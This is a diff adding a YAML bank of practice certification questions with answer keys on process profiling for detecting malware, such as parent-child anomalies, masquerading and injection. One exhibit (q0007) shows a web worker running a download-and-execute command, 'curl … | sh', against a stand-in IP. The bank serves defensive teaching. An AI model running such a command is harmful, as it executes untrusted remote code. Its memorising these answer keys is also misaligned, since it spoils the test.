@@ -1,0 +1,573 @@
+certification: ccnacbr-200-201-v1.2
+topic: 5.8.c
+questions:
+- id: ccnacbr-200-201-v1.2-5.8.c-q0001
+  difficulty: easy
+  type: single
+  question: Why does a server profile include the list of normally running processes?
+  choices:
+  - id: A
+    text: Because the process list determines the server's network speed
+    explanation: Incorrect. Unrelated.
+  - id: B
+    text: Because process lists contain the server's purchase order number
+    explanation: Incorrect. Unrelated.
+  - id: C
+    text: Because running processes never change on any server
+    explanation: Incorrect. They change, but within patterns.
+  - id: D
+    text: Unknown or misplaced processes stand out against the known list
+    explanation: Correct. A baseline makes malicious processes visible.
+  answer:
+  - D
+  explanation: Processes are where malware actually executes.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0002
+  difficulty: easy
+  type: single
+  question: Which Linux command lists all processes with PID, parent PID, user and command line?
+  choices:
+  - id: A
+    text: ls -l /home
+    explanation: Incorrect. Lists files.
+  - id: B
+    text: ps -eo pid,ppid,user,cmd
+    explanation: Correct. Shows key attributes for every process.
+  - id: C
+    text: mount -o remount,ro / (remount root read-only)
+    explanation: Incorrect. Lists mounted file systems.
+  - id: D
+    text: hostname
+    explanation: Incorrect. Shows host name.
+  answer:
+  - B
+  explanation: Parent-child relationships and command lines are essential for triage.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0003
+  difficulty: easy
+  type: single
+  question: Which PowerShell cmdlet lists running processes with their owners when run as administrator?
+  choices:
+  - id: A
+    text: Get-Process -IncludeUserName
+    explanation: Correct. Adds the UserName property.
+  - id: B
+    text: Get-Item -Path HKLM:\SOFTWARE\Microsoft\Windows
+    explanation: Incorrect. Gets files or registry items.
+  - id: C
+    text: Get-Location
+    explanation: Incorrect. Shows current path.
+  - id: D
+    text: Get-Random
+    explanation: Incorrect. Generates numbers.
+  answer:
+  - A
+  explanation: Combine with executable path and signature checks.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0004
+  difficulty: easy
+  type: single
+  question: Which Sysmon event ID records process creation with command line and hashes?
+  choices:
+  - id: A
+    text: Event ID 3
+    explanation: Incorrect. Network connection.
+  - id: B
+    text: Event ID 11
+    explanation: Incorrect. File create.
+  - id: C
+    text: Event ID 1
+    explanation: Correct. Process creation.
+  - id: D
+    text: Event ID 22
+    explanation: Incorrect. DNS query.
+  answer:
+  - C
+  explanation: Windows Security event 4688 also records process creation if enabled.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0005
+  difficulty: easy
+  type: single
+  question: On Linux, where can an analyst confirm the actual executable behind a running process?
+  choices:
+  - id: A
+    text: /etc/issue and /etc/issue.net
+    explanation: Incorrect. Login banner.
+  - id: B
+    text: /var/mail
+    explanation: Incorrect. Mail spool.
+  - id: C
+    text: /proc/<pid>/exe
+    explanation: Correct. A symbolic link to the executable, even if deleted.
+  - id: D
+    text: /boot/grub
+    explanation: Incorrect. Boot loader.
+  answer:
+  - C
+  explanation: A link showing '(deleted)' indicates the binary was removed after starting, a common malware trick.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0006
+  difficulty: easy
+  type: single
+  question: Which attribute of a process is most useful to detect masquerading as a system binary?
+  choices:
+  - id: A
+    text: Its window title
+    explanation: Incorrect. Easily faked and often absent.
+  - id: B
+    text: Its process ID number
+    explanation: Incorrect. Random.
+  - id: C
+    text: Its memory usage at one moment
+    explanation: Incorrect. Variable.
+  - id: D
+    text: Its executable path
+    explanation: Correct. svchost.exe outside C:\Windows\System32 is suspicious.
+  answer:
+  - D
+  explanation: Path, signature, hash and parent are stronger than the name.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0007
+  difficulty: medium
+  type: single
+  question: Refer to the exhibit. Which process is the most suspicious?
+  exhibit: |
+    PID   PPID  USER      CMD
+    1     0     root      /sbin/init
+    902   1     root      nginx: master process /usr/sbin/nginx
+    903   902   www-data  nginx: worker process
+    4410  903   www-data  /bin/sh -c curl -s hxxp://203.0.113.140/k | sh
+    880   1     postgres  /usr/lib/postgresql/14/bin/postgres
+  choices:
+  - id: A
+    text: PID 1 /sbin/init
+    explanation: Incorrect. Normal.
+  - id: B
+    text: PID 4410, a shell spawned by the nginx worker running curl | sh
+    explanation: Correct. Web worker spawning a downloader shell indicates exploitation or a webshell.
+  - id: C
+    text: PID 902 nginx master
+    explanation: Incorrect. Normal.
+  - id: D
+    text: PID 880 postgres
+    explanation: Incorrect. Normal.
+  answer:
+  - B
+  explanation: Abnormal parent-child relationships are among the best process indicators.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0008
+  difficulty: medium
+  type: single
+  question: Why is winword.exe spawning powershell.exe a classic alert?
+  choices:
+  - id: A
+    text: Office applications rarely start PowerShell legitimately; it often indicates a malicious macro
+    explanation: Correct. Unusual parent-child chain.
+  - id: B
+    text: Because PowerShell may only be started by explorer.exe in any normal Windows configuration or session
+    explanation: Incorrect. Many processes start it legitimately.
+  - id: C
+    text: Because Word cannot run on servers
+    explanation: Incorrect. Irrelevant.
+  - id: D
+    text: Because PowerShell is malware
+    explanation: Incorrect. It is a legitimate tool.
+  answer:
+  - A
+  explanation: Maps to the exploitation/execution stage of an intrusion.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0009
+  difficulty: medium
+  type: multiple
+  question: Which TWO process characteristics are common indicators of malware on Windows? (Choose two.)
+  choices:
+  - id: A
+    text: Running from C:\Windows\System32 with a valid Microsoft signature
+    explanation: Incorrect. Expected for system binaries.
+  - id: B
+    text: Having a low PID
+    explanation: Incorrect. Not an indicator.
+  - id: C
+    text: Running from a user-writable folder such as AppData\Local\Temp
+    explanation: Correct. Malware often runs from temp paths.
+  - id: D
+    text: Using little CPU
+    explanation: Incorrect. Not an indicator.
+  - id: E
+    text: Being unsigned while claiming to be a Microsoft binary
+    explanation: Correct. Signature mismatch.
+  answer:
+  - C
+  - E
+  explanation: Location and signature checks quickly filter suspicious processes.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0010
+  difficulty: medium
+  type: single
+  question: Why should process baselines include the expected parent for key processes?
+  choices:
+  - id: A
+    text: Because parents determine how much memory a child process may use on the system
+    explanation: Incorrect. Not the security reason.
+  - id: B
+    text: System processes have predictable parents, so a different parent reveals injection or masquerading
+    explanation: Correct. Parentage is predictable for system processes.
+  - id: C
+    text: Because every process has the same parent
+    explanation: Incorrect. Not true.
+  - id: D
+    text: Because parent PIDs never change
+    explanation: Incorrect. PIDs change across boots.
+  answer:
+  - B
+  explanation: For example, lsass.exe should be started by wininit.exe.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0011
+  difficulty: medium
+  type: single
+  question: Which statement about command-line logging is correct?
+  choices:
+  - id: A
+    text: It is unnecessary because process names alone are enough to detect all malware
+    explanation: Incorrect. Names are insufficient.
+  - id: B
+    text: It encrypts commands
+    explanation: Incorrect. Not true.
+  - id: C
+    text: It shows the arguments used, revealing encoded commands and download URLs
+    explanation: Correct. Arguments often expose malicious intent.
+  - id: D
+    text: It is only available on Linux
+    explanation: Incorrect. Windows supports it.
+  answer:
+  - C
+  explanation: Enable command-line auditing (4688 with command line, or Sysmon).
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0012
+  difficulty: medium
+  type: single
+  question: A process named 'kworker' runs as a user-space binary from /dev/shm. Why is this suspicious?
+  choices:
+  - id: A
+    text: Real kworker threads are kernel threads, not binaries in shared memory
+    explanation: Correct. Masquerading as a kernel thread.
+  - id: B
+    text: Because all processes in /dev/shm are part of the systemd init sequence
+    explanation: Incorrect. Not true.
+  - id: C
+    text: Because kworker is a Windows process
+    explanation: Incorrect. It is Linux.
+  - id: D
+    text: Because /dev/shm cannot store files
+    explanation: Incorrect. It can.
+  answer:
+  - A
+  explanation: Kernel threads appear in brackets ([kworker/0:1]) and have no executable.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0013
+  difficulty: medium
+  type: single
+  question: Why should process lists be normalized (strip PIDs, sort) before comparing snapshots?
+  choices:
+  - id: A
+    text: Because sorting process lists removes malware automatically
+    explanation: Incorrect. It does not.
+  - id: B
+    text: Because PIDs are confidential
+    explanation: Incorrect. Not confidential.
+  - id: C
+    text: Because diff tools cannot read numbers
+    explanation: Incorrect. They can.
+  - id: D
+    text: Volatile values create noise that hides real changes
+    explanation: Correct. Normalization yields meaningful diffs.
+  answer:
+  - D
+  explanation: Compare executable paths, users and arguments.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0014
+  difficulty: medium
+  type: single
+  question: Which process behaviour suggests credential dumping on a Windows server?
+  choices:
+  - id: A
+    text: Explorer opening a folder window
+    explanation: Incorrect. Normal.
+  - id: B
+    text: The print spooler processing jobs
+    explanation: Incorrect. Normal.
+  - id: C
+    text: Windows Update downloading and staging cumulative patches overnight
+    explanation: Incorrect. Normal.
+  - id: D
+    text: An unknown process opening a handle to lsass.exe memory
+    explanation: Correct. LSASS holds credentials.
+  answer:
+  - D
+  explanation: Sysmon event 10 (process access) can capture handle access to lsass.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0015
+  difficulty: medium
+  type: single
+  question: An analyst finds a legitimate tool (rclone) running on a file server. How should the profile treat it?
+  choices:
+  - id: A
+    text: As suspicious unless approved, because it is a dual-use exfiltration tool
+    explanation: Correct. Context determines legitimacy.
+  - id: B
+    text: As always safe because it is open-source software available from public repositories
+    explanation: Incorrect. Origin does not mean approved.
+  - id: C
+    text: As malware to be deleted immediately without analysis
+    explanation: Incorrect. Investigate first.
+  - id: D
+    text: As irrelevant to security
+    explanation: Incorrect. Highly relevant.
+  answer:
+  - A
+  explanation: Living-off-the-land and dual-use tools require context-based analysis.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0016
+  difficulty: medium
+  type: single
+  question: Which method helps confirm that a process binary is legitimate?
+  choices:
+  - id: A
+    text: Checking whether its file name and description sound like an official vendor component
+    explanation: Incorrect. Names can be faked.
+  - id: B
+    text: Checking its hash and code signature against known-good sources
+    explanation: Correct. Reputation and signature validation.
+  - id: C
+    text: Checking its CPU usage
+    explanation: Incorrect. Not proof.
+  - id: D
+    text: Checking its icon
+    explanation: Incorrect. Icons can be copied.
+  answer:
+  - B
+  explanation: Hash lookups and signature verification give stronger confidence.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0017
+  difficulty: hard
+  type: multiple
+  question: Which TWO findings would most strongly indicate process injection? (Choose two.)
+  choices:
+  - id: A
+    text: A process using the expected DLLs from System32
+    explanation: Incorrect. Normal.
+  - id: B
+    text: A process started by its usual parent
+    explanation: Incorrect. Normal.
+  - id: C
+    text: Memory regions marked executable and writable with no backing file inside a legitimate process
+    explanation: Correct. Classic injected code sign.
+  - id: D
+    text: A legitimate process making network connections it never makes in the baseline
+    explanation: Correct. Behaviour change suggests injected code.
+  - id: E
+    text: A process with a valid signature and expected path
+    explanation: Incorrect. Normal.
+  answer:
+  - C
+  - D
+  explanation: Memory analysis and behavioural baselines reveal injection.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0018
+  difficulty: hard
+  type: single
+  question: Refer to the exhibit. What does this output indicate?
+  exhibit: |
+    $ ls -l /proc/7123/exe
+    lrwxrwxrwx 1 root root 0 Dec 29 03:02 /proc/7123/exe -> /tmp/.cache/upd (deleted)
+    $ cat /proc/7123/cmdline | tr '\0' ' '
+    [kthreadd]
+  choices:
+  - id: A
+    text: A normal kernel thread that is waiting for I/O to complete
+    explanation: Incorrect. Kernel threads have no exe link.
+  - id: B
+    text: A package update in progress
+    explanation: Incorrect. Not consistent.
+  - id: C
+    text: A deleted binary from a hidden temp folder masquerading as a kernel thread
+    explanation: Correct. Several evasion techniques together.
+  - id: D
+    text: A crashed process
+    explanation: Incorrect. It is running.
+  answer:
+  - C
+  explanation: Copy the binary from /proc/7123/exe before it is lost and capture memory.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0019
+  difficulty: hard
+  type: single
+  question: Why can process baselines on servers be stricter than on user workstations?
+  choices:
+  - id: A
+    text: Because servers are unable to start any new processes once installation and hardening are complete
+    explanation: Incorrect. They can.
+  - id: B
+    text: Servers run a stable, limited set of services, so deviations are rarer and more meaningful
+    explanation: Correct. Lower variability.
+  - id: C
+    text: Because workstations have no processes
+    explanation: Incorrect. Not true.
+  - id: D
+    text: Because servers do not need monitoring
+    explanation: Incorrect. They do.
+  answer:
+  - B
+  explanation: Application allow-listing is also more practical on servers.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0020
+  difficulty: hard
+  type: single
+  question: A process baseline shows sqlservr.exe as normal. During an incident it spawns cmd.exe. What does this suggest?
+  choices:
+  - id: A
+    text: Command execution through the database, for example via xp_cmdshell abuse
+    explanation: Correct. Unusual child of a database process.
+  - id: B
+    text: A normal database backup job that always opens a command prompt
+    explanation: Incorrect. Not typical.
+  - id: C
+    text: An antivirus scan
+    explanation: Incorrect. Unrelated.
+  - id: D
+    text: A Windows update
+    explanation: Incorrect. Unrelated.
+  answer:
+  - A
+  explanation: Database processes spawning shells usually indicate SQL injection or abuse of stored procedures.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0021
+  difficulty: hard
+  type: single
+  question: Which approach reduces the risk of trusting a compromised system's own process listing?
+  choices:
+  - id: A
+    text: Running the same ps command twice and checking that the results match
+    explanation: Incorrect. Same compromised tool.
+  - id: B
+    text: Rebooting to refresh the process list
+    explanation: Incorrect. Destroys evidence.
+  - id: C
+    text: Comparing live output with memory analysis or EDR telemetry from outside the host
+    explanation: Correct. Independent sources.
+  - id: D
+    text: Trusting the output if it looks clean
+    explanation: Incorrect. Rootkits make output look clean.
+  answer:
+  - C
+  explanation: Rootkits can hide processes from live tools.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
+- id: ccnacbr-200-201-v1.2-5.8.c-q0022
+  difficulty: hard
+  type: single
+  question: Which process profile entry best supports detection of a cryptocurrency miner on a server?
+  choices:
+  - id: A
+    text: The server's asset tag number and warranty end date recorded in the CMDB
+    explanation: Incorrect. Unrelated.
+  - id: B
+    text: The keyboard layout
+    explanation: Incorrect. Unrelated.
+  - id: C
+    text: The number of USB ports
+    explanation: Incorrect. Unrelated.
+  - id: D
+    text: Expected CPU usage ranges per process and the approved process list
+    explanation: Correct. Miners cause sustained high CPU from unexpected processes.
+  answer:
+  - D
+  explanation: Resource baselines complement the process list.
+  references:
+  - https://man7.org/linux/man-pages/man1/ps.1.html
+  - https://attack.mitre.org/
+  - https://csrc.nist.gov/pubs/sp/800/61/r2/final
+  source: original
